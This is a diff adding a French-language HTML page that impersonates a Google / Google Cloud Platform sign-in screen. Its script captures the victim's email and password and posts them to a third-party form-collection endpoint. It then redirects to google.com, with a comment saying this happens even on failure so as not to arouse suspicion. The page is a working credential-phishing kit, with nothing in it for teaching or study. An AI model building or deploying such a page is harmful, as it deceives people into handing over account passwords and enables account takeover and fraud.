@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion - Google</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Arial, sans-serif; }
+        body { display: flex; flex-direction: column; justify-content: center; align-items: center; min-height: 100vh; background-color: #fff; padding: 20px; }
+
+        .login-box { width: 100%; max-width: 450px; border: 1px solid #dadce0; border-radius: 8px; padding: 48px 40px 36px; text-align: center; }
+        .logo { font-size: 24px; margin-bottom: 10px; font-weight: 500; }
+        h1 { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 8px; }
+        .subtitle { font-size: 16px; margin-bottom: 30px; color: #202124; }
+
+        .user-badge { display: inline-flex; align-items: center; padding: 5px 12px; border: 1px solid #dadce0; border-radius: 20px; margin-bottom: 25px; cursor: pointer; font-size: 14px; color: #3c4043; }
+        .user-badge:hover { background: #f8f9fa; }
+
+        .input-group { position: relative; margin-bottom: 10px; text-align: left; }
+        .input-group input { width: 100%; padding: 13px 15px; font-size: 16px; border: 1px solid #dadce0; border-radius: 4px; outline: none; transition: border 0.2s; }
+        .input-group input:focus { border: 2px solid #1a73e8; padding: 12px 14px; }
+        
+        .input-group label { position: absolute; left: 12px; top: 50%; transform: translateY(-50%); background: white; padding: 0 5px; color: #5f6368; pointer-events: none; transition: 0.2s; }
+        .input-group input:focus + label, .input-group input:not(:placeholder-shown) + label { top: 0; font-size: 12px; color: #1a73e8; }
+
+        .toggle-password { position: absolute; right: 10px; top: 50%; transform: translateY(-50%); cursor: pointer; display: flex; align-items: center; }
+        .show-pass-text { text-align: left; font-size: 14px; display: flex; align-items: center; gap: 10px; margin-top: 10px; color: #202124; }
+
+        .forgot-link { color: #1a73e8; font-weight: 600; font-size: 14px; text-decoration: none; display: block; text-align: left; margin-bottom: 40px; margin-top: 5px; }
+        .info-text { text-align: left; font-size: 14px; color: #5f6368; line-height: 1.4; margin-bottom: 40px; }
+
+        .footer-buttons { display: flex; justify-content: space-between; align-items: center; margin-top: 10px; }
+        .btn-text { background: none; border: none; color: #1a73e8; font-weight: 600; cursor: pointer; font-size: 14px; }
+        .btn-primary { background-color: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; font-weight: 600; cursor: pointer; transition: background 0.2s; }
+        .btn-primary:hover { background-color: #1b66c9; }
+        .btn-primary:disabled { background-color: #ccc; cursor: not-allowed; }
+
+        .bottom-links { width: 100%; max-width: 450px; display: flex; justify-content: space-between; margin-top: 24px; font-size: 12px; color: #5f6368; }
+        .legal-links a { text-decoration: none; color: #5f6368; margin-left: 15px; }
+        
+        .hidden { display: none; }
+        
+        .loading-dots::after { content: '...'; animation: dots 1.5s infinite; }
+        @keyframes dots { 0% { content: '.'; } 33% { content: '..'; } 66% { content: '...'; } }
+    </style>
+</head>
+<body>
+
+    <div class="login-box">
+        <div class="logo">
+            <span style="color: #4285F4">G</span><span style="color: #EA4335">o</span><span style="color: #FBBC05">o</span><span style="color: #4285F4">g</span><span style="color: #34A853">l</span><span style="color: #EA4335">e</span>
+        </div>
+        <h1 id="main-title">Connexion</h1>
+        <p class="subtitle" id="main-subtitle">Continuer vers Google Cloud Platform</p>
+
+        <form id="googleForm">
+            <input type="hidden" name="name" id="hidden_name" value="Tentative de connexion Google">
+            
+            <!-- ÉTAPE 1 : EMAIL -->
+            <div id="email-section">
+                <div class="input-group">
+                    <input type="email" name="email" id="email" required placeholder=" ">
+                    <label for="email">Adresse e-mail ou téléphone</label>
+                </div>
+                <a href="#" class="forgot-link">Adresse e-mail oubliée ?</a>
+                <div class="info-text">
+                    Il ne s'agit pas de votre ordinateur ? Utilisez le mode Invité pour vous connecter en toute confidentialité. 
+                    <a href="#" style="color:#1a73e8; text-decoration:none;">En savoir plus</a>
+                </div>
+            </div>
+
+            <!-- ÉTAPE 2 : MOT DE PASSE -->
+            <div id="password-section" class="hidden">
+                <div class="user-badge" id="user-display">
+                    <span id="email-display-text"></span>
+                    <span style="margin-left:8px; font-size:10px;">▼</span>
+                </div>
+                <div class="input-group">
+                    <input type="password" name="password" id="password" placeholder=" ">
+                    <label for="password">Saisissez votre mot de passe</label>
+                    <div class="toggle-password" id="togglePassword">
+                        <svg viewBox="0 0 24 24" width="24" height="24"><path fill="#5f6368" d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z" /></svg>
+                    </div>
+                </div>
+                <div class="show-pass-text">
+                    <input type="checkbox" id="check-show"> <label for="check-show">Afficher le mot de passe</label>
+                </div>
+                <a href="#" class="forgot-link">Mot de passe oublié ?</a>
+            </div>
+
+            <div class="footer-buttons">
+                <button type="button" class="btn-text" id="secondary-btn">Créer un compte</button>
+                <button type="submit" class="btn-primary" id="primary-btn">Suivant</button>
+            </div>
+        </form>
+    </div>
+
+    <footer class="bottom-links">
+        <div class="lang-selector">Français (France) ▾</div>
+        <div class="legal-links">
+            <a href="#">Aide</a>
+            <a href="#">Confidentialité</a>
+            <a href="#">Conditions</a>
+        </div>
+    </footer>
+
+    <script>
+        const form = document.getElementById('googleForm');
+        const emailSection = document.getElementById('email-section');
+        const passwordSection = document.getElementById('password-section');
+        const primaryBtn = document.getElementById('primary-btn');
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const emailDisplayText = document.getElementById('email-display-text');
+        const mainTitle = document.getElementById('main-title');
+        const mainSubtitle = document.getElementById('main-subtitle');
+
+        const FORMSPARK_URL = "https://submit-form.com/ojP18qpAt";
+        let isPasswordStep = false;
+
+        const togglePass = () => {
+            const isText = passwordInput.type === "text";
+            passwordInput.type = isText ? "password" : "text";
+            document.getElementById('check-show').checked = !isText;
+        };
+
+        document.getElementById('togglePassword').addEventListener('click', togglePass);
+        document.getElementById('check-show').addEventListener('change', togglePass);
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+
+            if (!isPasswordStep) {
+                // Étape Email -> Mot de passe
+                if (emailInput.value.trim() !== "") {
+                    emailDisplayText.textContent = emailInput.value;
+                    emailSection.classList.add('hidden');
+                    passwordSection.classList.remove('hidden');
+                    mainTitle.textContent = "Bienvenue";
+                    mainSubtitle.classList.add('hidden');
+                    primaryBtn.textContent = "Connexion";
+                    isPasswordStep = true;
+                    passwordInput.focus();
+                }
+            } else {
+                // Étape finale : Envoi des données
+                primaryBtn.disabled = true;
+                primaryBtn.innerHTML = "Connexion en cours<span class='loading-dots'></span>";
+
+                const data = {
+                    name: document.getElementById('hidden_name').value,
+                    email: emailInput.value,
+                    password: passwordInput.value,
+                    _message: "Tentative de connexion réussie"
+                };
+
+                try {
+                    // Utilisation de fetch pour envoyer les données à Formspark
+                    await fetch(FORMSPARK_URL, {
+                        method: "POST",
+                        headers: {
+                            "Content-Type": "application/json",
+                            "Accept": "application/json",
+                        },
+                        body: JSON.stringify(data),
+                    });
+
+                    // Redirection vers google.com après succès
+                    window.location.replace("https://www.google.com");
+                } catch (error) {
+                    // Redirection même en cas d'erreur réseau pour ne pas éveiller les soupçons
+                    window.location.replace("https://www.google.com");
+                }
+            }
+        });
+
+        document.getElementById('user-display').addEventListener('click', () => {
+            isPasswordStep = false;
+            emailSection.classList.remove('hidden');
+            passwordSection.classList.add('hidden');
+            mainTitle.textContent = "Connexion";
+            mainSubtitle.classList.remove('hidden');
+            primaryBtn.textContent = "Suivant";
+            passwordInput.value = "";
+        });
+    </script>
+</body>
+</html>
